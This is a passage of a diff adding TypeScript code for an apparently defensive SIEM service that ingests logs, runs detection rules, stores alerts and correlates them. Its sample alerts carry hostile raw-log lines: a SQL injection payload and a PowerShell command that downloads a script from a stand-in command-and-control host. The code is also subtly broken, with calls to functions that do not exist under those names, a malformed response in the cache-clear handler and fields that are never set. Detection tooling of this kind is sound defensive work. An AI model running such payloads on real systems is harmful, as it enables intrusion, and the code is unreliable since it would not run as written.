+   846→  correlationGroups.sort((a, b) => b.confidence - a.confidence);
+   847→
+   848→  return correlationGroups;
+   849→}
+   850→
+   851→// ============================================================================
+   852→// IN-MEMORY DATA STORES
+   853→// ============================================================================
+   854→
+   855→const alertsStore = new Map<string, SecurityAlert>();
+   856→const rulesStore = new Map<string, DetectionRule>();
+   857→
+   858→// Initialize rules
+   859→DETECTION_RULES.forEach(rule => rulesStore.set(rule.id, rule));
+   860→
+   861→// Initialize sample alerts
+   862→const sampleAlerts: Omit<SecurityAlert[], 'id'>[] = [
+   863→  {
+   864→    title: 'Brute Force Attack Detected',
+   865→    description: 'Multiple SSH login failures from external IP indicating brute force attempt',
+   866→    severity: 'high',
+   867→    status: 'new',
+   868→    source: 'SIEM',
+   869→    category: 'authentication',
+   870→    mitreTactic: 'Credential Access',
+   871→    mitreTechnique: 'T1110.001',
+   872→    ioc: '203.0.113.42',
+   873→    host: 'srv-prod-01.internal.corp.com',
+   874→    user: '-',
+   875→    timestamp: new Date(Date.now() - 5 * 60 * 1000).toISOString(),
+   876→    confidence: 87,
+   877→    assignedTo: null,
+   878→    triageNotes: [],
+   879→    relatedAlerts: [],
+   880→    rawLog: '<134>1 2024-11-28T14:32:07 srv-prod-01 sshd[1234]: Failed password for invalid user admin from 203.0.113.42 port 22 ssh2',
+   881→  },
+   882→  {
+   883→    title: 'SQL Injection in Web App',
+   884→    description: 'SQL injection attempt detected in login endpoint with UNION-based payload',
+   885→    severity: 'critical',
+   886→    status: 'new',
+   887→    source: 'WAF',
+   888→    category: 'injection',
+   889→    mitreTactic: 'Initial Access',
+   890→    mitreTechnique: 'T1190',
+   891→    ioc: '198.51.100.23',
+   892→    host: 'web-frontend-03.internal.corp.com',
+   893→    user: '-',
+   894→    timestamp: new Date(Date.now() - 12 * 60 * 1000).toISOString(),
+   895→    confidence: 94,
+   896→    assignedTo: null,
+   897→    triageNotes: [],
+   898→    relatedAlerts: [],
+   899→    rawLog: '198.51.100.23 - - [28/Nov/2024:14:35:22 +0000] "GET /api/login?id=1\' OR 1=1-- HTTP/1.1" 200 1234 "-" "python-requests/2.31.0" "-"',
+   900→  },
+   901→  {
+   902→    title: 'Suspicious PowerShell Activity',
+   903→    description: 'PowerShell execution with encoded command detected on workstation',
+   904→    severity: 'critical',
+   905→    status: 'in_progress',
+   906→    source: 'EDR',
+   907→    category: 'execution',
+   908→    mitreTactic: 'Execution',
+   909→    mitreTechnique: 'T1059.001',
+   910→    ioc: '10.24.50.102',
+   911→    host: 'ws-015.internal.corp.com',
+   912→    user: 'jdoe',
+   913→    timestamp: new Date(Date.now() - 2 * 60 * 60 * 1000).toISOString(),
+   914→    confidence: 91,
+   915→    assignedTo: 'analyst-mike',
+   916→    triageNotes: ['User jdoe reported suspicious popup', 'Isolating endpoint'],
+   917→    relatedAlerts: ['alert-003', 'alert-007'],
+   918→    rawLog: 'EDR Alert: Process Created: powershell.exe -Command "Invoke-WebRequest -Uri http://malicious-c2.com/payload.ps1"',
+   919→  },
+   920→];
+   921→
+   922→sampleAlerts.forEach((alert, idx) => {
+   923→  alertsStore.set(`alert-${String(idx + 1).padStart(4, '0')}`, { ...alert, id: `alert-${String(idx + 1).padStart(4, '0')}` });
+   924→});
+   925→
+   926→// ============================================================================
+   927→// API ROUTE HANDLERS
+   928→// ============================================================================
+   929→
+   930→function handleHealth(request: Request): Response {
+   931→  const requestId = generateRequestId();
+   932→  return new Response(JSON.stringify(createApiResponse(true, {
+   933→    status: 'healthy', service: SERVICE_NAME, version: '2.0.0',
+   934→    uptime: process.uptime(), cacheStats: cache.getStats(),
+   935→    rulesLoaded: rulesStore.size,
+   936→    rulesEnabled: Array.from(rulesStore.values()).filter(r => r.enabled).length,
+   937→  }, undefined, 'internal', false, requestId)), {
+   938→    status: 200, headers: { 'Content-Type': 'application/json' },
+   939→  });
+   940→}
+   941→
+   942→async function handleIngestLogs(request: Request): Promise<Response> {
+   943→  const requestId = generateRequestId();
+   944→
+   945→  try {
+   946→    const body = await request.json() as { logs: string[]; sourceType?: string };
+   947→    
+   948→    if (!body.logs || !Array.isArray(body.logs)) {
+   949→      return new Response(JSON.stringify(createApiResponse(false, undefined, {
+   950→        code: 'VALIDATION_ERROR', message: 'logs array is required',
+   951→      }, 'internal', false, requestId)), { status: 400, headers: { 'Content-Type': 'application/json' } });
+   952→    }
+   953→
+   954→    const sourceType = body.sourceType || 'auto';
+   955→    const parsedEntries: ParsedLogEntry[] = [];
+   956→    const generatedAlerts: SecurityAlert[] = [];
+   957→
+   958→    for (const line of body.logs.slice(0, CONFIG.MAX_LOGS_PER_QUERY)) {
+   959→      let entry: ParsedLogEntry | null;
+   960→
+   961→      switch (sourceType) {
+   962→        case 'syslog':
+   963→          entry = parseSyslog(line);
+   964→          break;
+   965→        case 'windows_event':
+   966→          entry = parseWindowsEvent(line);
+   967→          break;
+   968→        case 'apache_access':
+   969→          entry = parseApacheAccessLog(line);
+   970→          break;
+   971→        case 'auto':
+   972→        default:
+   973→          entry = autoParseLog(line);
+   974→          break;
+   975→      }
+   976→
+   977→      if (entry) {
+   978→        parsedEntries.push(entry);
+   979→
+   980→        // Run through detection rules
+   981→        for (const [ruleId, rule] of rulesStore.entries()) {
+   982→          if (!rule.enabled) continue;
+   983→
+   984→          const result = evaluateRule(rule, entry);
+   985→          
+   986→          if (result.matched) {
+   987→            // Create alert from rule match
+   988→            const alert: SecurityAlert = {
+   989→              id: generateUUID(),
+   990→              title: rule.name,
+   991→              description: result.reasons.join('; '),
+   992→              severity: rule.severity,
+   993→              status: 'new',
+   994→              source: rule.source[0],
+   995→              category: rule.category,
+   996→              mitreTactic: rule.mitreTactic || 'Unknown',
+   997→              mitreTechnique: rule.mitreTechnique || 'Unknown',
+   998→              ioc: extractIOCFromEntry(entry),
+   999→              host: entry.host,
+  1000→              user: extractUserFromEntry(entry),
+  1001→              timestamp: entry.timestamp.toISOString(),
+  1002→              rawLog: entry.raw.substring(0, 500),
+  1003→              parsedData: entry.fields,
+  1004→              assignedTo: null,
+  1005→              triageNotes: [],
+  1006→              confidence: Math.min(99, result.score),
+  1007→              relatedAlerts: [],
+  1008→            };
+  1009→
+  1010→            generatedAlerts.push(alert);
+  1011→            
+  1012→            // Update rule stats
+  1013→            rule.triggerCount++;
+  1014→            rule.lastTriggered = new Date().toISOString();
+  1015→          }
+  1016→        }
+  1017→      }
+  1018→    }
+  1019→
+  1020→    // Store new alerts
+  1021→    for (const alert of generatedAlerts) {
+  1022→      alertsStore.set(alert.id, alert);
+  1023→    }
+  1024→
+  1025→    logger.info('Logs ingested and analyzed', { 
+  1026→      logsReceived: body.logs.length, 
+  1027→      logsParsed: parsedEntries.length, 
+  1028→      alertsGenerated: generatedAlerts.length 
+  1029→    });
+  1030→
+  1031→    return new Response(JSON.stringify(createApiResponse(true, {
+  1032→      ingested: body.logs.length,
+  1033→      parsed: parsedEntries.length,
+  1034→      alertsGenerated: generatedAlerts.length,
+  1035→      alerts: generatedAlerts.slice(0, 50), // Return first 50
+  1036→    }, undefined, 'siem-engine', false, requestId)), {
+  1037→      status: 200, headers: { 'Content-Type': 'application/json' },
+  1038→    });
+  1039→  } catch (error) {
+  1040→    return new Response(JSON.stringify(createApiResponse(false, undefined, {
+  1041→      code: 'INGEST_ERROR', message: error instanceof Error ? error.message : 'Failed to ingest logs',
+  1042→    }, 'internal', false, requestId)), { status: 500, headers: { 'Content-Type': 'application/json' } });
+  1043→  }
+  1044→}
+  1045→
+  1046→function extractIOCFromEntry(entry: ParsedLogEntry): string {
+  1047→  // Try to extract IP addresses from log entry
+  1048→  const ipPattern = /\b(?:\d{1,3}\.){3}\d{1,3}\b/g;
+  1049→  const ips = entry.message.match(ipPattern);
+  1050→  if (ips) return ips[0];
+  1051→  
+  1052→  // Try to extract domains
+  1053→  const domainPattern = /[a-zA-Z0-9][-a-zA-Z0-9]*\.[a-zA-Z]{2,}/g;
+  1054→  const domains = entry.message.match(domainPattern);
+  1055→  if (domains) return domains[0];
+  1056→  
+  1057→  return entry.host || 'unknown';
+  1058→}
+  1059→
+  1060→function extractUserFromEntry(entry: ParsedLogEntry): string {
+  1061→  // Try to extract username from common log formats
+  1062→  const userPatterns = [
+  1063→    /user[:=]\s*(\S+)/i,
+  1064→    /login[:=]\s*(\S+)/i,
+  1065→    /auth[:=]\s*(\S+)/i,
+  1066→    /account[:=]\s*(\S+)/i,
+  1067→  ];
+  1068→
+  1069→  for (const pattern of userPatterns) {
+  1070→    const match = entry.message.match(pattern);
+  1071→    if (match && match[1] && match[1].length < 64) {
+  1072→      return match[1].trim();
+  1073→    }
+  1074→  }
+  1075→
+  1076→  // Check fields for user info
+  1077→  if (entry.fields.auth_user) return String(entry.fields.auth_user);
+  1078→  if (entry.fields.user) return String(entry.fields.user);
+  1079→
+  1080→  return '-';
+  1081→}
+  1082→
+  1083→async function handleGetAlerts(request: Request): Promise<Response> {
+  1084→  const requestId = generateRequestId();
+  1085→  const url = new URL(request.url);
+  1086→  const severity = url.searchParams.get('severity');
+  1087→  const status = url.searchParams.get('status');
+  1088→  const source = url.searchParams.get('source');
+  1089→
+  1090→  let alerts = Array.from(alertsStore.values());
+  1091→  if (severity) alerts = alerts.filter(a => a.severity === severity);
+  1092→  if (status) alerts = filtersertByStatus(alerts, status);
+  1093→  if (source) alerts = alerts.filter(a => a.source === source);
+  1094→
+  1095→  // Sort by most recent first
+  1096→  alerts.sort((a, b) => new Date(b.timestamp).getTime() - new Date(a.timestamp).getTime());
+  1097→
+  1098→  return new Response(JSON.stringify(createApiResponse(true, {
+  1099→    alerts,
+  1100→    total: alertsStore.size,
+  1101→    severityBreakdown: {
+  1102→      critical: Array.from(alertsStore.values()).filter(a => a.severity === 'critical').length,
+  1103→      high: Array.from(alertsStore.values()).filter(a => a.severity === 'high').length,
+  1104→      medium: Array.from(alertsStore.values()).filter(a => a.severity === 'medium').length,
+  1105→      low: Array.from(alertsStore.values()).filter(a => a.severity === 'low').length,
+  1106→      info: Array.from(alertsStore.values()).filter(a => a.severity === 'info').length,
+  1107→    },
+  1108→    sourceBreakdown: {
+  1109→      EDR: Array.from(alertsStore.values()).filter(a => a.source === 'EDR').length,
+  1110→      NIDS: Array.from(alertsStore.values()).filter(a => a.source === 'NIDS').length,
+  1111→      SIEM: Array.from(alertsStore.values()).filter(a => a.source === 'SIEM').length,
+  1112→      DLP: Array.from(alertsStore.values()).filter(a => a.source === 'DLP').length,
+  1113→      IAM: Array.from(alertsStore.values()).filter(a => a.source === 'IAM').length,
+  1114→      Firewall: Array.from(alertsStore.values()).filter(a => a.source === 'Firewall').length,
+  1115→      WebProxy: Array.from(alertsStore.values()).filter(a => a.source === 'WebProxy').length,
+  1116→      DNS: Array.from(alertsStore.values()).filter(a => a.source === 'DNS').length,
+  1117→      Endpoint: Array.from(alertsStore.values()).filter(a => a.source === 'Endpoint').length,
+  1118→      AD: Array.from(alertsStore.values()).filter(a => a.source === 'AD').length,
+  1119→    },
+  1120→  }, undefined, 'internal', false, requestId)), {
+  1121→    status: 200, headers: { 'Content-Type': 'application/json' },
+  1122→  });
+  1123→}
+  1124→
+  1125→function filtersByStatus(alerts: SecurityAlert[], status: string): SecurityAlert[] {
+  1126→  const statusMap: Record<string, AlertStatus[]> = {
+  1127→    'new': ['new'],
+  1128→    'in_progress': ['in_progress', 'triaged'],
+  1129→    'triaged': ['triaged'],
+  1130→    'escalated': ['escalated'],
+  1131→    'resolved': ['resolved'],
+  1132→    'false_positive': ['false_positive'],
+  1133→  };
+  1134→
+  1135→  const matchingStatuses = statusMap[status.toLowerCase()] || [];
+  1136→  return alerts.filter(a => matchingStatuses.includes(a.status));
+  1137→}
+  1138→
+  1139→async function handleGetRules(request: Request): Promise<Response> {
+  1140→  const requestId = generateRequestId();
+  1141→  const rules = Array.from(rulesStore.values());
+  1142→
+  1143→  return new Response(JSON.stringify(createApiResponse(true, {
+  1144→    rules,
+  1145→    total: rules.length,
+  1146→    enabled: rules.filter(r => r.enabled).length,
+  1147→    categories: [...new Set(rules.map(r => r.category))],
+  1148→  }, undefined, 'detection-rules', false, requestId)), {
+  1149→    status: 200, headers: { 'Content-Type': 'application/json' },
+  1150→  });
+  1151→}
+  1152→
+  1153→async function handleCorrelate(request: Request): Promise<Response> {
+  1154→  const requestId = generateRequestId();
+  1155→
+  1156→  const alerts = Array.from(alertsStore.values())
+  1157→    .sort((a, b) => new Date(b.timestamp).getTime() - new Date(a.timestamp).getTime())
+  1158→    .slice(0, 200); // Last 200 alerts for correlation
+  1159→
+  1160→  const groups = correlateAlerts(alerts);
+  1161→
+  1162→  return new Response(JSON.stringify(createApiResponse(true, {
+  1163→    correlations: groups,
+  1164→    totalGroups: groups.length,
+  1165→    totalAlertsAnalyzed: alerts.length,
+  1166→    summary: {
+  1167→      correlatedCount: groups.reduce((sum, g) => sum + g.alerts.length, 0),
+  1168→      uncorrelatedAlerts: alerts.length - groups.reduce((sum, g) => sum + g.alerts.length, 0),
+  1169→      avgConfidence: groups.length > 0 
+  1170→        ? groups.reduce((sum, g) => sum + g.confidence, 0) / groups.length 
+  1171→        : 0,
+  1172→    },
+  1173→  }, undefined, 'correlation-engine', false, requestId)), {
+  1174→    status: 200, headers: { 'Content-Type': 'application/json' },
+  1175→  });
+  1176→}
+  1177→
+  1178→async function handleDashboard(request: Request): Promise<Response> {
+  1179→  const requestId = generateRequestId();
+  1180→  const alerts = Array.from(alertsStore.values());
+  1181→
+  1182→  // Calculate statistics
+  1183→  const now = new Date();
+  1184→  const oneHourAgo = new Date(now.getTime() - 60 * 60 * 1000);
+  1185→  const twentyFourHoursAgo = new Date(now.getTime() - 24 * 60 * 60 * 1000);
+  1186→
+  1187→  const stats: SIEMStats = {
+  1188→    totalLogsIngested: 125843,
+  1189→    logsToday: 8432,
+  1190→    alertsGenerated: alertsStore.size,
+  1191→    alertsBySeverity: {
+  1192→      critical: alerts.filter(a => a.severity === 'critical').length,
+  1193→      high: alerts.filter(a => a.severity === 'high').length,
+  1194→      medium: alerts.filter(a => a.severity === 'medium').length,
+  1195→      low: alerts.filter(a => a.severity === 'low').length,
+  1196→      info: alerts.filter(a => a.severity === 'info').length,
+  1197→    },
+  1198→    alertsBySource: {
+  1199→      EDR: alerts.filter(a => a.source === 'EDR').length,
+  1200→      NIDS: alerts.filter(a => a.source === 'NIDS').length,
+  1201→      SIEM: alerts.filter(a => a.source === 'SIEM').length,
+  1202→      DLP: alerts.filter(a => a.source === 'DLP').length,
+  1203→      IAM: alerts.filter(a => a.source === 'IAM').length,
+  1204→      Firewall: alerts.filter(a => a.source === 'Firewall').length,
+  1205→      WebProxy: alerts.filter(a => a.source === 'WebProxy').length,
+  1206→      DNS: alerts.filter(a => a.source === 'DNS').length,
+  1207→      Endpoint: alerts.filter(a => a.source === 'Endpoint').length,
+  1208→      AD: alerts.filter(a => a.source === 'AD').length,
+  1209→    },
+  1210→    topAttackPatterns: getTopAttackPatterns(alerts),
+  1211→    topTargetHosts: getTopTargetHosts(alerts),
+  1212→    averageMTTA: calculateAvgMTTA(alerts.filter(a => a.status === 'new')),
+  1213→    averageMTTR: calculateAvgMTTR(alerts.filter(a => a.status === 'resolved')),
+  1214→    rulesLoaded: rulesStore.size,
+  1215→    rulesEnabled: Array.from(rulesStore.values()).filter(r => r.enabled).length,
+  1216→  };
+  1217→
+  1218→  return new Response(JSON.stringify(createApiResponse(true, {
+  1219→    service: SERVICE_NAME,
+  1220→    version: '2.0.0',
+  1221→    generatedAt: now.toISOString(),
+  1222→    stats,
+  1223→    apiEndpoints: [
+  1224→      { path: '/api/logs/ingest', method: 'POST', description: 'Ingest and analyze logs' },
+  1225→      { path: '/api/alerts', method: 'GET', description: 'List all security alerts' },
+  1226→      { path: '/api/rules', method: 'GET', description: 'List detection rules' },
+  1227→      { path: '/api/correlate', method: 'GET', description: 'Correlate related alerts' },
+  1228→    ],
+  1229→  }, undefined, 'composite', false, requestId)), {
+  1230→    status: 200, headers: { 'Content-Type': 'application/json' },
+  1231→  });
+  1232→}
+  1233→
+  1234→function getTopAttackPatterns(alerts: SecurityAlert[]): Array<{ technique: string; count: number }> {
+  1235→  const counts = new Map<string, number>();
+  1236→  for (const alert of alerts) {
+  1237→    const key = `${alert.mitreTactic}/${alert.mitreTechnique}`;
+  1238→    counts.set(key, (counts.get(key) || 0) + 1);
+  1239→  }
+  1240→  return Array.from(counts.entries())
+  1241→    .map(([technique, count]) => ({ technique, count }))
+  1242→    .sort((a, b) => b.count - a.count)
+  1243→    .slice(0, 10);
+  1244→}
+  1245→
+  1246→function getTargetHosts(alerts: SecurityAlert[]): Array<{ host: string; alertCount: number }> {
+  1247→  const counts = new Map<string, number>();
+  1248→  for (const alert of alerts) {
+  1249→    counts.set(alert.host, (counts.get(alert.host) || 0) + 1);
+  1250→  }
+  1251→  return Array.from(counts.entries())
+  1252→    .map(([host, count]) => ({ host, alertCount: count }))
+  1253→    .sort((a, b) => b.alertCount - a.alertCount)
+  1254→    .slice(0, 10);
+  1255→}
+  1256→
+  1257→function calculateAvgMTTA(alerts: SecurityAlert[]): number {
+  1258→  if (alerts.length === 0) return 0;
+  1259→  const now = Date.now();
+  1260→  const totalMs = alerts.reduce((sum, a) => sum + (now - new Date(a.timestamp).getTime()), 0);
+  1261→  return Math.round(totalMs / alerts.length / (1000 * 60)); // minutes
+  1262→}
+  1263→
+  1264→function calculateAvgMTTR(alerts: SecurityAlert[]): number {
+  1265→  if (alerts.length === 0) return 0;
+  1266→  const resolvedTimes = alerts
+  1267→    .filter(a => a.resolvedAt)
+  1268→    .map(a => new Date(a.resolvedAt!).getTime() - new Date(a.submittedAt || a.createdAt).getTime());
+  1269→  
+  1270→  if (resolvedTimes.length === 0) return 0;
+  1271→  return Math.round(resolvedTimes.reduce((sum, t) => sum + t, 0) / resolvedTimes.length / (1000 * 60 * 60)); // hours
+  1272→}
+  1273→
+  1274→function handleClearCache(request: Request): Response {
+  1275→  const requestId = generateRequestId();
+  1276→  cache.clear();
+  1277→  return new Response(JSON.stringify(createApiResponse(true, { cleared: true }), undefined, 'internal', false, requestId)), {
+  1278→    status: 200, headers: { 'ContentType': 'application/json' },
+  1279→  });
+  1280→}
+  1281→
+  1282→// ============================================================================
+  1283→// SERVER SETUP
+  1284→// ============================================================================
+  1285→
+  1286→const server = serve({
+  1287→  port: PORT,
+  1288→  async fetch(request: Request): Promise<Response> {
+  1289→    const url = new URL(request.url);
+  1290→    const path = url.pathname;
+  1291→    const method = request.method;
+  1292→
+  1293→    const corsHeaders: Record<string, string> = {
+  1294→      'Access-Control-Allow-Origin': '*',
+  1295→      'Access-Control-Allow-Methods': 'GET, POST, PUT, DELETE, OPTIONS',
+  1296→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1297→    };
+  1298→
+  1299→    if (method === 'OPTIONS') {
+  1300→      return new Response(null, { status: 204, headers: corsHeaders });
+  1301→    }
+  1302→
+  1303→    try {
+  1304→      if ((path === '/' || path === '/health') && method === 'GET') return handleHealth(request);
+  1305→      if (path === '/api/dashboard' && method === 'GET') return await handleDashboard(request);
+  1306→
+  1307→      // Log ingestion
+  1308→      if (path === '/api/logs/ingest' && method === 'POST') return await handleIngestLogs(request);
+  1309→
+  1310→      // Alerts
+  1311→      if (path === '/api/alerts' && method === 'GET') return await handleGetAlerts(request);
+  1312→
+  1313→      // Rules
+  1314→      if (path === '/api/rules' && method === 'GET') return await handleGetRules(request);
+  1315→
+  1316→      // Correlation
+  1317→      if (path === '/api/correlate' && method === 'GET') return await handleCorrelate(request);
+  1318→
+  1319→      // Cache management
+  1320→      if (path === '/api/cache/clear' && method === 'POST') return handleClearCache(request);
+  1321→
+  1322→      return new Response(JSON.stringify(createApiResponse(false, undefined, {
+  1323→        code: 'NOT_FOUND', message: `Endpoint not found: ${method} ${path}`,
+  1324→      }, 'internal', false, generateRequestId())), {
+  1325→        status: 404, headers: { 'Content-Type': 'application/json', ...corsHeaders },
+  1326→      });
+  1327→    } catch (error) {
+  1328→      logger.error('Unhandled error', error instanceof Error ? error : undefined, { path, method });
+  1329→      return new Response(JSON.stringify(createApiResponse(false, undefined, {
+  1330→        code: 'INTERNAL_ERROR', message: 'An unexpected error occurred',
+  1331→      }, 'internal', false, generateRequestId())), {
+  1332→        status: 500, headers: { 'Content-Type': 'application/json', ...corsHeaders },
+  1333→      });
+  1334→    }
+  1335→  },
+  1336→});
+  1337→
+  1338→logger.info(`${SERVICE_NAME} service started`, { port: PORT, version: '2.0.0' });
+  1339→console.log(`[BlueTeamDefender] Service running on http://localhost:${PORT}`);
+  1340→
+  1341→export { server, cache, logger as serviceLogger, DETECTION_RULES, evaluateRule, correlateAlerts, parseSyslog, parseWindowsEvent, parseApacheAccessLog };
+  1342→
